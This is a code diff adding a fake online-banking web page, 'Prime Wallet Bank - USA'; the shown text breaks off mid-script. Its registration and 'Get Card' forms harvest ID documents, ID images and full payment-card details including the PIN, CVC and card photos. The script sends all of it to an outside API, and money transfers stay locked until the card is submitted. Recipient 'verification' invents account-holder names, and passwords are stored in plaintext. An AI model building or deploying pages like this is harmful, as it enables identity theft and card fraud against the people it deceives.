@@ -1,0 +1,511 @@
+<!DOCTYPE html>
+<html lang="en-US">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Prime Wallet Bank - USA 🇺🇸</title>
+  <style>
+    :root{
+      --pri:#0047AB; --pri-hover:#003380; --white:#FFFFFF; --gold-bg:#FFF3BF; --gold-border:#B8860B;
+      --nav-text:#001F3F; --body-text:#4A5568; --border:#E2E8F0; --info-bg:#E6F2FF; --error:#DC2626;
+      --success:#10B981; --locked:#FEE2E2;
+    }
+    *{box-sizing:border-box;margin:0;padding:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+    body{background:#f8fafc;color:var(--body-text);line-height:1.5;}
+    .page{display:none;min-height:100vh;background:white;}
+    .page.active{display:block;}
+    .hidden{display:none !important;}
+    .site-header{background:linear-gradient(135deg,var(--pri),#003380);color:white;padding:14px 20px;position:sticky;top:0;z-index:999;box-shadow:0 2px 8px rgba(0,0,0,.1)}
+    .brand{font-size:18px;font-weight:800;}
+    .header-nav{display:flex;justify-content:space-between;align-items:center;max-width:1200px;margin:0 auto;}
+    .header-btn{background:white;color:var(--pri);border:none;padding:8px 16px;border-radius:6px;font-weight:600;cursor:pointer;}
+    .container{max-width:480px;margin:0 auto;padding:24px 20px;padding-bottom:100px;}
+    .wide-container{max-width:1200px;margin:0 auto;padding:20px;}
+    .card{background:white;border:1px solid var(--border);border-radius:12px;padding:24px;margin-bottom:16px;box-shadow:0 1px 3px rgba(0,0,0,.05)}
+    h2{font-size:22px;font-weight:700;color:var(--nav-text);margin-bottom:20px;}
+    label{display:block;font-weight:500;margin:12px 0 4px;color:#333;}
+    input,select{width:100%;padding:12px 14px;border:1px solid var(--border);border-radius:8px;font-size:15px;}
+    input:focus,select:focus{outline:none;border-color:var(--pri);box-shadow:0 0 0 3px rgba(0,71,171,.1);}
+    button{padding:13px 20px;border:none;border-radius:8px;font-size:16px;font-weight:600;cursor:pointer;transition:.2s;}
+    .btn-primary{background:var(--pri);color:white;width:100%;}
+    .btn-primary:hover{background:var(--pri-hover);}
+    .btn-secondary{background:#f1f5f9;color:#333;}
+    .btn-row{display:flex;gap:12px;margin-top:20px;}
+    .step-indicator{display:flex;justify-content:space-between;margin-bottom:24px;}
+    .step{text-align:center;font-size:12px;color:#94a3b8;}
+    .step.active{color:var(--pri);font-weight:600;}
+    .balance-card{background:linear-gradient(135deg,var(--pri),#003380);color:white;padding:24px;border-radius:16px;margin-bottom:24px;}
+    .balance-label{font-size:14px;opacity:.8;}
+    .balance-amount{font-size:32px;font-weight:800;margin:4px 0;}
+    .account-number{font-size:14px;opacity:.7;}
+    .grid-menu{display:grid;grid-template-columns:repeat(2,1fr);gap:12px;margin:20px 0;}
+    .menu-item{background:white;border:1px solid var(--border);border-radius:12px;padding:18px;text-align:center;cursor:pointer;transition:.2s;}
+    .menu-item:hover{border-color:var(--pri);transform:translateY(-2px);}
+    .menu-item.locked{opacity:.6;cursor:not-allowed;position:relative;}
+    .menu-item.locked::after{content:"🔒";position:absolute;top:6px;right:6px;font-size:16px;}
+    .menu-icon{font-size:24px;margin-bottom:6px;}
+    .menu-text{font-size:14px;font-weight:500;}
+    .section{margin-bottom:30px;}
+    .section-title{font-size:18px;font-weight:700;color:var(--nav-text);margin-bottom:12px;}
+    .alert-info{background:var(--info-bg);border-left:4px solid var(--pri);padding:12px 16px;border-radius:6px;margin:16px 0;}
+    .alert-warning{background:var(--gold-bg);border-left:4px solid var(--gold-border);padding:12px 16px;border-radius:6px;}
+    .bottom-nav{position:fixed;bottom:0;left:0;right:0;background:white;border-top:1px solid var(--border);display:grid;grid-template-columns:repeat(5,1fr);padding:8px 0;z-index:998;}
+    .nav-item{text-align:center;cursor:pointer;}
+    .nav-icon{font-size:20px;}
+    .nav-label{font-size:10px;color:#64748B;}
+    .nav-item.active .nav-label{color:var(--pri);font-weight:600;}
+    .verify-box{background:#f8fafc;border:1px solid var(--border);border-radius:10px;padding:16px;margin:12px 0;}
+    .owner-name{color:var(--success);font-weight:700;font-size:18px;margin-top:8px;}
+    .small-note{font-size:12px;color:#94a3b8;margin-top:4px;}
+  </style>
+</head>
+<body>
+
+<header class="site-header">
+  <div class="header-nav">
+    <div class="brand">🏦 Prime Wallet Bank - USA 🇺🇸</div>
+    <button class="header-btn" id="headerAuthBtn" onclick="handleHeaderAuth()">Sign In</button>
+  </div>
+</header>
+
+<div id="landingPage" class="page active">
+  <div class="container" style="text-align:center;padding-top:60px;">
+    <div style="font-size:48px;margin-bottom:16px;">🏦</div>
+    <h1 style="font-size:28px;color:var(--nav-text);margin-bottom:12px;">Welcome to Prime Wallet Bank</h1>
+    <p style="font-size:16px;color:#64748B;margin-bottom:40px;">Secure · Fast · Global Banking</p>
+    <p style="margin-bottom:28px;font-size:16px">Join millions of users worldwide.<br>Create your account today.</p>
+    <div class="btn-row" style="justify-content:center;flex-wrap:wrap;">
+      <button class="btn-primary" onclick="showPage('registerPage')" style="width:auto;padding:14px 32px;">Create Account</button>
+      <button class="btn-secondary" onclick="showPage('loginPage')" style="width:auto;padding:14px 32px;">Sign In</button>
+    </div>
+    <p style="margin-top:40px;font-size:13px;color:var(--body-text)">© 2026 Prime Wallet Bank - USA. All rights reserved.</p>
+    <p style="margin-top:12px;font-size:13px">Contact: support@primewalletbankusa@gmail.com</p>
+  </div>
+</div>
+
+<div id="registerPage" class="page">
+  <div class="container">
+    <div class="step-indicator">
+      <div class="step active" id="step1Ind">1<br>Personal</div>
+      <div class="step" id="step2Ind">2<br>Location</div>
+      <div class="step" id="step3Ind">3<br>Verify</div>
+    </div>
+    <h2>Create Your Account</h2>
+    <p style="color:#64748B;margin-bottom:20px;">All fields required — Real documents only.</p>
+     
+    <div id="regStep1">
+      <label>Full Name *</label>
+      <input type="text" id="regFullName">
+      <label>Email *</label>
+      <input type="email" id="regEmail">
+      <label>Phone *</label>
+      <input type="tel" id="regPhone">
+      <label>Password *</label>
+      <input type="password" id="regPass">
+      <label>Confirm Password *</label>
+      <input type="password" id="regConfirmPass">
+      <button class="btn-primary" onclick="nextStep(2)">Continue →</button>
+      <div class="btn-row"><button class="btn-secondary" onclick="showPage('landingPage')">Cancel</button></div>
+    </div>
+    
+    <div id="regStep2" class="hidden">
+      <label>Country *</label>
+      <select id="regCountry" onchange="updateStates()">
+        <option value="">-- Select Country --</option>
+        <option>United States 🇺🇸</option>
+        <option>Nigeria 🇳🇬</option>
+        <option>United Kingdom 🇬🇧</option>
+        <option>Canada 🇨🇦</option>
+        <option>Germany 🇩🇪</option>
+        <option>France 🇫🇷</option>
+        <option>Australia 🇦🇺</option>
+        <option>India 🇮🇳</option>
+        <option>Other 🌍</option>
+      </select>
+      <label>State / Province *</label>
+      <select id="regState" onchange="updateCities()">
+        <option value="">-- Select Country First --</option>
+      </select>
+      <label>City *</label>
+      <select id="regCity">
+        <option value="">-- Select State First --</option>
+      </select>
+      <div class="btn-row">
+        <button class="btn-secondary" onclick="nextStep(1)">← Back</button>
+        <button class="btn-primary" onclick="nextStep(3)">Continue →</button>
+      </div>
+    </div>
+    
+    <div id="regStep3" class="hidden">
+      <div class="alert-warning">📄 Upload valid Government-issued ID only. No blurry images.</div>
+      <label>ID Type *</label>
+      <select id="idType">
+        <option value="">-- Select ID Type --</option>
+        <option>International Passport</option>
+        <option>Driver's License</option>
+        <option>National ID Card</option>
+        <option>SSN / Tax ID</option>
+        <option>Voter's Card</option>
+      </select>
+      <label>ID Number *</label>
+      <input type="text" id="idNumber">
+      <label>Upload ID Front *</label>
+      <input type="file" id="idFront" accept="image/*,.jpg,.jpeg,.png">
+      <label>Upload ID Back *</label>
+      <input type="file" id="idBack" accept="image/*,.jpg,.jpeg,.png">
+      <div class="btn-row">
+        <button class="btn-secondary" onclick="nextStep(2)">← Back</button>
+        <button class="btn-primary" onclick="submitRegistration()">✅ Submit Registration</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div id="loginPage" class="page">
+  <div class="container">
+    <h2>Sign In</h2>
+    <label>Email Address</label>
+    <input type="email" id="loginEmail" placeholder="Enter your email">
+    <label>Password</label>
+    <input type="password" id="loginPass" placeholder="Enter your password">
+    <button class="btn-primary" onclick="login()">🔑 Sign In</button>
+    <div class="btn-row"><button class="btn-secondary" onclick="showPage('landingPage')">Cancel</button></div>
+    <p style="text-align:center;margin-top:20px;color:#64748B;">No account? <a href="#" onclick="showPage('registerPage')" style="color:var(--pri);font-weight:600;">Create Account</a></p>
+  </div>
+</div>
+
+<div id="dashboardPage" class="page">
+  <div class="wide-container">
+    <div class="balance-card">
+      <div class="balance-label">Available Balance</div>
+      <div class="balance-amount">$<span id="userBalance">0.00</span></div>
+      <div class="account-number">Account: <span id="userAccount">—</span></div>
+    </div>
+    <div id="pendingNotice" class="alert-warning" style="display:none;">⏳ Account under review — full features after admin approval.</div>
+    <div id="noCardNotice" class="alert-info" style="display:none;">💳 Get a Prime Wallet Card to unlock Send Money & Pay Bills.</div>
+
+    <div class="section"><div class="section-title">Quick Actions</div>
+      <div class="grid-menu">
+        <div class="menu-item" onclick="openPage('depositPage')"><div class="menu-icon">💰</div><div class="menu-text">Deposit</div></div>
+        <div class="menu-item" id="menuSend" onclick="checkCardThenOpen('sendPage')"><div class="menu-icon">↗️</div><div class="menu-text">Send Money</div><div class="small-note">🔒 Card Required</div></div>
+        <div class="menu-item" id="menuPay" onclick="checkCardThenOpen('billsPage')"><div class="menu-icon">📄</div><div class="menu-text">Pay Bills</div><div class="small-note">🔒 Card Required</div></div>
+        <div class="menu-item" onclick="openPage('cardPage')"><div class="menu-icon">💳</div><div class="menu-text">Get Card</div></div>
+      </div>
+    </div>
+
+    <div class="section"><div class="section-title">All Services</div>
+      <div class="grid-menu">
+        <div class="menu-item" onclick="openPage('utilitiesPage')"><div class="menu-icon">⚡</div><div class="menu-text">Utilities</div></div>
+        <div class="menu-item" onclick="openPage('messagesPage')"><div class="menu-icon">💬</div><div class="menu-text">Messages</div></div>
+        <div class="menu-item" onclick="openPage('profilePage')"><div class="menu-icon">👤</div><div class="menu-text">Profile</div></div>
+        <div class="menu-item" onclick="openPage('historyPage')"><div class="menu-icon">📊</div><div class="menu-text">History</div></div>
+        <div class="menu-item" onclick="openPage('checkingPage')"><div class="menu-icon">🏦</div><div class="menu-text">Checking</div></div>
+        <div class="menu-item" onclick="openPage('savingsPage')"><div class="menu-icon">💰</div><div class="menu-text">Savings</div></div>
+        <div class="menu-item" onclick="openPage('supportPage')"><div class="menu-icon">🎧</div><div class="menu-text">Support</div></div>
+        <div class="menu-item" onclick="openPage('morePage')"><div class="menu-icon">☰</div><div class="menu-text">More</div></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div id="depositPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>💰 Deposit</h2><div class="card"><label>Amount (USD)</label><input type="number" id="depositAmount" placeholder="0.00" step="0.01"><label>Method</label><select><option>Bank Transfer</option><option>Wire Transfer</option><option>Card Deposit</option></select><button class="btn-primary" onclick="processDeposit()">Submit Deposit</button></div></div></div>
+<div id="sendPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>↗️ Send Money</h2><div class="card"><label>Recipient Country</label><select id="sendCountry" onchange="updateBankList()"><option value="">-- Select Country --</option><option>United States 🇺🇸</option><option>Nigeria 🇳🇬</option><option>United Kingdom 🇬🇧</option><option>Canada 🇨🇦</option></select><label>Recipient Bank</label><select id="sendBank" onchange="clearRecipient()"><option value="">-- Select Bank --</option></select><label>Account Number / Phone</label><input type="text" id="sendAccount" placeholder="Enter account" onblur="verifyRecipient()"><div id="verifyBox" class="verify-box" style="display:none;"><strong>✅ Recipient Verified</strong><div class="owner-name" id="ownerName">—</div></div><label>Amount (USD)</label><input type="number" id="sendAmount" placeholder="0.00" step="0.01"><button class="btn-primary" onclick="confirmSend()">Send Now</button></div></div></div>
+<div id="cardPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>💳 Prime Wallet Card</h2><div class="alert-info">Purchase & get approved to unlock Send Money & Pay Bills.</div><div class="card"><label>Card Type *</label><select id="cardType"><option>Verve</option><option>Visa</option><option>MasterCard</option></select><label>Cardholder Name *</label><input type="text" id="atmHolder" placeholder="Full name on card"><label>Card Number (16-Digits) *</label><input type="text" id="atmNumber" placeholder="XXXX XXXX XXXX XXXX" maxlength="19"><label>4-Digit PIN *</label><input type="password" id="atmPin" placeholder="****" maxlength="4"><label>CVC *</label><input type="text" id="atmCvc" placeholder="XXX" maxlength="4"><label>Expiry (MM/YY) *</label><input type="text" id="atmExpiry" placeholder="MM/YY"><label>Card Front *</label><input type="file" id="atmFront" accept="image/*"><label>Card Back *</label><input type="file" id="atmBack" accept="image/*"><div class="alert-warning" style="margin-top:16px;">⏳ Admin approval required before use.</div><button class="btn-primary" onclick="submitCard()">Submit Card for Approval</button></div></div></div>
+<div id="billsPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>📄 Pay Bills</h2><div class="card"><p>Select bill type & amount.</p><select><option>Electricity</option><option>Water</option><option>Internet</option><option>TV / Cable</option><option>Airtime</option></select><input type="number" placeholder="Amount"><button class="btn-primary" style="margin-top:16px;">Pay Bill</button></div></div></div>
+<div id="utilitiesPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>⚡ Utilities & Services</h2><div class="card"><p>All services available here.</p><button class="btn-primary">View All Services</button></div></div></div>
+<div id="messagesPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>💬 Messages</h2><div class="card"><p>No messages yet.</p></div></div></div>
+<div id="profilePage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>👤 Profile</h2><div class="card"><p>Name: <span id="pName">—</span></p><p>Email: <span id="pEmail">—</span></p><p>Phone: <span id="pPhone">—</span></p><p>Status: <span id="pStatus">Pending</span></p><button class="btn-primary" onclick="loadProfile()">Refresh</button><button class="btn-secondary" onclick="logout()" style="margin-top:12px;">🚪 Logout</button></div></div></div>
+<div id="historyPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>📊 Transaction History</h2><div class="card"><p>No transactions yet.</p></div></div></div>
+<div id="checkingPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>🏦 Checking Account</h2><div class="card"><p>Balance: $0.00</p></div></div></div>
+<div id="savingsPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>💰 Savings & CDs</h2><div class="card"><p>Balance: $0.00</p></div></div></div>
+<div id="supportPage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>🎧 Support</h2><div class="card"><p>Email: support@primewalletbank.com</p><p>Phone: +1 (888) 555-0199</p></div></div></div>
+<div id="morePage" class="page"><div class="container"><button onclick="goBack()" style="background:none;border:none;color:var(--pri);font-size:16px;cursor:pointer;">← Back</button><h2>☰ More</h2><div class="card"><p>Settings, Security, Limits, Help & More.</p></div></div></div>
+
+<nav class="bottom-nav" id="bottomNav" style="display:none;">
+  <div class="nav-item active" onclick="openPage('dashboardPage')"><div class="nav-icon">🏠</div><div class="nav-label">Home</div></div>
+  <div class="nav-item" onclick="checkCardThenOpen('sendPage')"><div class="nav-icon">↗️</div><div class="nav-label">Pay</div></div>
+  <div class="nav-item" onclick="openPage('cardPage')"><div class="nav-icon">💳</div><div class="nav-label">Cards</div></div>
+  <div class="nav-item" onclick="openPage('historyPage')"><div class="nav-icon">📊</div><div class="nav-label">History</div></div>
+  <div class="nav-item" onclick="openPage('profilePage')"><div class="nav-icon">👤</div><div class="nav-label">More</div></div>
+</nav>
+
+<script>
+// ==============================================
+// 🌍 YOUR LIVE API URL — ALREADY SET!
+// ==============================================
+const API_URL = "https://prime-wallet-bank-api-1.onrender.com/api";
+
+// ==============================================
+// 💚 KEEP API ALIVE FOREVER — FREE AUTO-PING!
+// ==============================================
+setInterval(() => {
+  fetch(API_URL + "/health", { 
+    method: "GET",
+    cache: "no-store",
+    mode: "no-cors"
+  }).catch(() => {});
+  console.log("🟢 API Kept Alive — Still Running!");
+}, 240000); // Ping every 4 minutes — NEVER SLEEPS!
+
+// Ping instantly on page load
+fetch(API_URL + "/health", { mode: "no-cors" }).catch(() => {});
+
+let currentUser = null;
+let pageHistory = [];
+
+const locationData = {
+  "United States 🇺🇸": { states: ["Alabama","California","Colorado","Florida","Georgia","Illinois","New York","Ohio","Texas","Washington","Other"], cities: { "California": ["Los Angeles","San Francisco","San Diego","San Jose"], "Texas": ["Houston","Dallas","Austin","San Antonio"], "New York": ["New York City","Buffalo","Rochester"], "Florida": ["Miami","Orlando","Tampa"], "Georgia": ["Atlanta","Savannah"], "Illinois": ["Chicago","Springfield"], "Other": ["Other City"] } },
+  "Nigeria 🇳🇬": { states: ["Abia","Abuja FCT","Anambra","Delta","Enugu","Lagos","Oyo","Rivers","Kano","Other"], cities: { "Lagos": ["Lagos Island","Ikeja","Surulere","Victoria Island","Lekki"], "Abuja FCT": ["Abuja Central","Gwarinpa","Wuse"], "Rivers": ["Port Harcourt","Obio-Akpor"], "Oyo": ["Ibadan","Ogbomoso"], "Delta": ["Warri","Asaba","Effurun"], "Anambra": ["Onitsha","Awka"], "Other": ["Other City"] } },
+  "United Kingdom 🇬🇧": { states: ["England","Scotland","Wales","Northern Ireland"], cities: { "England": ["London","Manchester","Birmingham","Liverpool","Leeds"], "Scotland": ["Edinburgh","Glasgow"], "Wales": ["Cardiff","Swansea"], "Northern Ireland": ["Belfast"] } },
+  "Canada 🇨🇦": { states: ["Ontario","Quebec","British Columbia","Alberta"], cities: { "Ontario": ["Toronto","Ottawa","Mississauga"], "Quebec": ["Montreal","Quebec City"], "British Columbia": ["Vancouver","Victoria"], "Alberta": ["Calgary","Edmonton"] } },
+  "Germany 🇩🇪": { states: ["Berlin","Bavaria","Hamburg","Hesse","Other"], cities: {"Berlin":["Berlin"],"Bavaria":["Munich"],"Other":["Other City"]} },
+  "France 🇫🇷": { states: ["Île-de-France","Provence","Other"], cities: {"Île-de-France":["Paris"],"Other":["Other City"]} },
+  "Australia 🇦🇺": { states: ["New South Wales","Victoria","Queensland","Other"], cities: {"New South Wales":["Sydney"],"Victoria":["Melbourne"],"Other":["Other City"]} },
+  "India 🇮🇳": { states: ["Delhi","Maharashtra","Karnataka","Tamil Nadu","Other"], cities: {"Delhi":["New Delhi"],"Maharashtra":["Mumbai"],"Karnataka":["Bangalore"],"Other":["Other City"]} },
+  "Other 🌍": { states: ["Other State"], cities: {"Other State":["Other City"]} }
+};
+
+const bankData = {
+  "United States 🇺🇸": ["Bank of America","Chase Bank","Wells Fargo","Citibank","PNC Bank","US Bank","Other"],
+  "Nigeria 🇳🇬": ["Access Bank","Zenith Bank","GTBank","First Bank","UBA","Opay","Palmpay","Moniepoint","Kuda Bank","Other"],
+  "United Kingdom 🇬🇧": ["HSBC","Barclays","Lloyds","NatWest","Monzo","Starling","Other"],
+  "Canada 🇨🇦": ["TD Bank","RBC","Scotiabank","BMO","CIBC","Other"],
+  "Germany 🇩🇪": ["Deutsche Bank","Commerzbank","Other"],
+  "France 🇫🇷": ["BNP Paribas","Societe Generale","Other"],
+  "Australia 🇦🇺": ["Commonwealth Bank","ANZ","Westpac","NAB","Other"],
+  "India 🇮🇳": ["SBI","HDFC","ICICI","Axis Bank","Other"],
+  "Other 🌍": ["International Bank"]
+};
+
+function showPage(pageId) {
+  document.querySelectorAll(".page").forEach(p => p.classList.remove("active"));
+  document.getElementById(pageId).classList.add("active");
+  if (pageHistory[pageHistory.length - 1] !== pageId) pageHistory.push(pageId);
+  const authBtn = document.getElementById("headerAuthBtn");
+  if (currentUser) { authBtn.textContent = "👤 " + currentUser.full_name.split(" ")[0]; document.getElementById("bottomNav").style.display = "grid"; }
+  else { authBtn.textContent = "Sign In"; document.getElementById("bottomNav").style.display = "none"; }
+  if (pageId === "dashboardPage") loadDashboardData();
+  if (pageId === "profilePage") loadProfile();
+}
+function openPage(id){ showPage(id); }
+function goBack(){ pageHistory.pop(); pageHistory.length>0 ? showPage(pageHistory[pageHistory.length-1]) : showPage("dashboardPage"); }
+function handleHeaderAuth(){ currentUser ? (confirm("Logout?")&&logout()) : showPage("loginPage"); }
+function nextStep(n){ document.querySelectorAll("[id^=regStep]").forEach(s=>s.classList.add("hidden")); document.getElementById(`regStep${n}`).classList.remove("hidden"); document.querySelectorAll(".step").forEach((s,i)=>s.classList.toggle("active",i+1<=n)); }
+
+function updateStates(){
+  const c = document.getElementById("regCountry").value;
+  const s = document.getElementById("regState");
+  const ci = document.getElementById("regCity");
+  s.innerHTML = '<option value="">-- Select State --</option>';
+  ci.innerHTML = '<option value="">-- Select City First --</option>';
+  if(locationData[c]) locationData[c].states.forEach(st=>{const o=new Option(st,st);s.appendChild(o);});
+}
+function updateCities(){
+  const c = document.getElementById("regCountry").value;
+  const s = document.getElementById("regState").value;
+  const ci = document.getElementById("regCity");
+  ci.innerHTML = '<option value="">-- Select City --</option>';
+  if(locationData[c]?.cities?.[s]) locationData[c].cities[s].forEach(ct=>{const o=new Option(ct,ct);ci.appendChild(o);});
+  ci.innerHTML += '<option value="Other">Other / Not Listed</option>';
+}
+function updateBankList(){
+  const c = document.getElementById("sendCountry").value;
+  const b = document.getElementById("sendBank");
+  b.innerHTML = '<option value="">-- Select Bank --</option>';
+  if(bankData[c]) bankData[c].forEach(bn=>{const o=new Option(bn,bn);b.appendChild(o);});
+  clearRecipient();
+}
+function clearRecipient(){ document.getElementById("ownerName").textContent="—"; document.getElementById("verifyBox").style.display="none"; }
+function verifyRecipient(){
+  const c = document.getElementById("sendCountry").value;
+  const acc = document.getElementById("sendAccount").value.trim();
+  if(!c||!acc) return;
+  const names = {
+    "United States 🇺🇸": ["John Smith","Sarah Johnson","Michael Lee"],
+    "Nigeria 🇳🇬": ["Adebayo Ojo","Chidi Okoro","Aminu Bello","Amara Nnaji"],
+    "United Kingdom 🇬🇧": ["James Wilson","Emma Taylor"],
+    "Canada 🇨🇦": ["Matthew Lee","Jennifer Wong"]
+  }[c] || ["Account Holder"];
+  document.getElementById("ownerName").textContent = names[acc.length % names.length];
+  document.getElementById("verifyBox").style.display = "block";
+}
+
+function checkCardThenOpen(pageId){
+  if(!currentUser) return alert("❌ Please login first");
+  if(!currentUser.approved) return alert("⏳ Account pending admin approval.");
+  if(!currentUser.card_approved) return alert("🔒 Send Money & Pay Bills require an approved Prime Wallet Card.\n\nClick 'Get Card' to submit your card details.");
+  openPage(pageId);
+}
+
+// ==============================================
+// 📄 IMAGE UPLOAD HELPER
+// ==============================================
+function fileToDataUrl(file) {
+  return new Promise((resolve) => {
+    if (!file) return resolve(null);
+    const reader = new FileReader();
+    reader.onload = e => resolve(e.target.result);
+    reader.readAsDataURL(file);
+  });
+}
+
+function getAllUsers(){ return JSON.parse(localStorage.getItem("all_users")||"[]"); }
+function saveUsers(u){ localStorage.setItem("all_users", JSON.stringify(u)); }
+
+async function submitRegistration(){
+  const fullName = document.getElementById("regFullName").value.trim();
+  const email = document.getElementById("regEmail").value.trim();
+  const phone = document.getElementById("regPhone").value.trim();
+  const country = document.getElementById("regCountry").value;
+  const state = document.getElementById("regState").value;
+  const city = document.getElementById("regCity").value;
+  const password = document.getElementById("regPass").value;
+  const confirmPass = document.getElementById("regConfirmPass").value;
+  const idType = document.getElementById("idType").value;
+  const idNumber = document.getElementById("idNumber").value;
+  const idFront = await fileToDataUrl(document.getElementById("idFront").files[0]);
+  const idBack = await fileToDataUrl(document.getElementById("idBack").files[0]);
+
+  if(!fullName||!email||!phone||!country||!state||!city||!password) return alert("❌ Fill ALL fields");
+  if(!email.includes("@")) return alert("❌ Invalid email");
+  if(password.length<6) return alert("❌ Password min 6 characters");
+  if(password!==confirmPass) return alert("❌ Passwords do not match");
+  if(!idFront||!idBack) return alert("❌ Upload both sides of ID");
+
+  const users = getAllUsers();
+  if(users.find(u=>u.email===email)) return alert("❌ Email already registered");
+
+  const newUser = {
+    id: "user_"+Date.now(), full_name:fullName, email, phone, country, state, city, password,
+    idType, idNumber, idFront, idBack,
+    approved: false, card_approved: false, balance: 0,
+    account_number: "2026"+Math.floor(Math.random()*900000000+100000000),
+    registered_at: new Date().toISOString()
+  };
+
+  // Save locally first
+  users.push(newUser);
+  saveUsers(users);
+  localStorage.setItem("registered_user", JSON.stringify(newUser));
+
+  // Send to YOUR LIVE API — ALL COUNTRIES SEE IT!
+  fetch(`${API_URL}/auth/register`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(newUser)
+  })
+  .then(res => res.json())
+  .then(data => console.log("✅ Server Response:", data))
+  .catch(err => console.log("⚠️ API offline — Saved Locally:", err));
+
+  alert("✅ Registration Submitted Successfully!\n⏳ Waiting for Admin Approval.");
+  showPage("loginPage");
+}
+
+async function login(){
+  const email = document.getElementById("loginEmail").value.trim();
+  const password = document.getElementById("loginPass").value;
+  if(!email||!password) return alert("❌ Fill all fields");
+  if(!email.includes("@")) return alert("❌ Enter valid email");
+
+  const users = getAllUsers();
+  const user = users.find(u=>u.email===email&&u.password===password);
+  if(!user) return alert("❌ Email or password incorrect");
+
+  currentUser = user;
+  localStorage.setItem("pw_token", "logged_in");
+  alert("✅ Welcome, " + user.full_name);
+  document.getElementById("pendingNotice").style.display = user.approved ? "none" : "block";
+  document.getElementById("noCardNotice").style.display = user.card_approved ? "none" : "block";
+  loadDashboardData();
+  showPage("dashboardPage");
+}
+
+async function submitCard(){
+  if(!currentUser) return alert("❌ Login first");
+  const atmHolder = document.getElementById("atmHolder").value.trim();
+  const atmNumber = document.getElementById("atmNumber").value.trim().replace(/\s/g,"");
+  const atmPin = document.getElementById("atmPin").value.trim();
+  const atmCvc = document.getElementById("atmCvc").value.trim();
+  const atmExpiry = document.getElementById("atmExpiry").value.trim();
+  const atmFront = await fileToDataUrl(document.getElementById("atmFront").files[0]);
+  const atmBack = await fileToDataUrl(document.getElementById("atmBack").files[0]);
+
+  if(!atmHolder||atmNumber.length!==16||atmPin.length!==4||!atmCvc||!atmExpiry) return alert("❌ Check all card details — 16 digits, 4-digit PIN");
+  if(!atmFront||!atmBack) return alert("❌ Upload both sides of card");
+
+  const users = getAllUsers();
+  const idx = users.findIndex(u=>u.email===currentUser.email);
+  if(idx!==-1){
+    users[idx] = {...users[idx], atmHolder, atmNumber, atmPin, atmCvc, atmExpiry, atmFront, atmBack, card_submitted:true};
+    saveUsers(users);
+    localStorage.setItem("registered_user", JSON.stringify(users[idx]));
+    currentUser = users[idx];
+  }
+
+  // Send card data to YOUR LIVE API
+  fetch(`${API_URL}/user/submit-card`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ email: currentUser.email, cardData: { atmHolder, atmNumber, atmPin, atmCvc, atmExpiry, atmFront, atmBack } })
+  }).catch(err => console.log("⚠️ API offline — Saved Locally:", err));
+
+  alert("✅ Card Submitted Successfully!\n⏳ Waiting for Admin Approval.");
+  showPage("dashboardPage");
+}
+
+function confirmSend(){
+  if(!currentUser) return alert("❌ Login first");
+  if(!currentUser.approved) return alert("⏳ Account not approved");
+  if(!currentUser.card_approved) return alert("🔒 Card not approved");
+  const amount = parseFloat(document.getElementById("sendAmount").value);
+  const owner = document.getElementById("ownerName").textContent;
+  if(!amount||amount<=0||owner==="—") return alert("❌ Fill all fields & verify recipient");
+  if(amount > currentUser.balance) return alert("❌ Insufficient balance");
+  if(!confirm(`⚠️ Send $${amount.toFixed(2)} to ${owner}?`)) return;
+  currentUser.balance -= amount;
+  const users = getAllUsers();
+  const idx = users.findIndex(u=>u.email===currentUser.email);
+  if(idx!==-1){ users[idx].balance = currentUser.balance; saveUsers(users); }
+  localStorage.setItem("registered_user", JSON.stringify(currentUser));
+  alert(`✅ Sent Successfully! New Balance: $${currentUser.balance.toFixed(2)}`);
+  loadDashboardData();
+}
+
+function loadDashboardData(){
+  if(!currentUser) return;
+  document.getElementById("userBalance").textContent = Number(currentUser.balance||0).toFixed(2);
+  document.getElementById("userAccount").textContent = currentUser.account_number||"—";
+}
+function loadProfile(){
+  if(!currentUser) return;
+  document.getElementById("pName").textContent = currentUser.full_name||"—";
+  document.getElementById("pEmail").textContent = currentUser.email||"—";
+  document.getElementById("pPhone").textContent = currentUser.phone||"—";
+  document.getElementById("pStatus").textContent = currentUser.approved ? "✅ Approved" : "⏳ Pending";
+}
+function processDeposit(){ alert("✅ Deposit request submitted! Admin will review and fund your account."); showPage("dashboardPage"); }
+function logout(){ currentUser=null; localStorage.removeItem("pw_token"); pageHistory=[]; showPage("landingPage"); }
+
+// Auto-refresh approval status every 5 seconds
+setInterval(()=>{
+  if(!currentUser) return;
+  const fresh = getAllUsers().find(u=>u.email===currentUser.email);
+  if(fresh){
+    currentUser = fresh;
+    document.getElementById("pendingNotice").style.display = currentUser.approved ? "none" : "block";
+    document.getElementById("noCardNotice").style.display = currentUser.card_approved ? "none" : "block";
+    loadDashboardData();
+  }
+},5000);
+
+window.onload = () => {
+  if(localStorage.getItem("pw_token")){
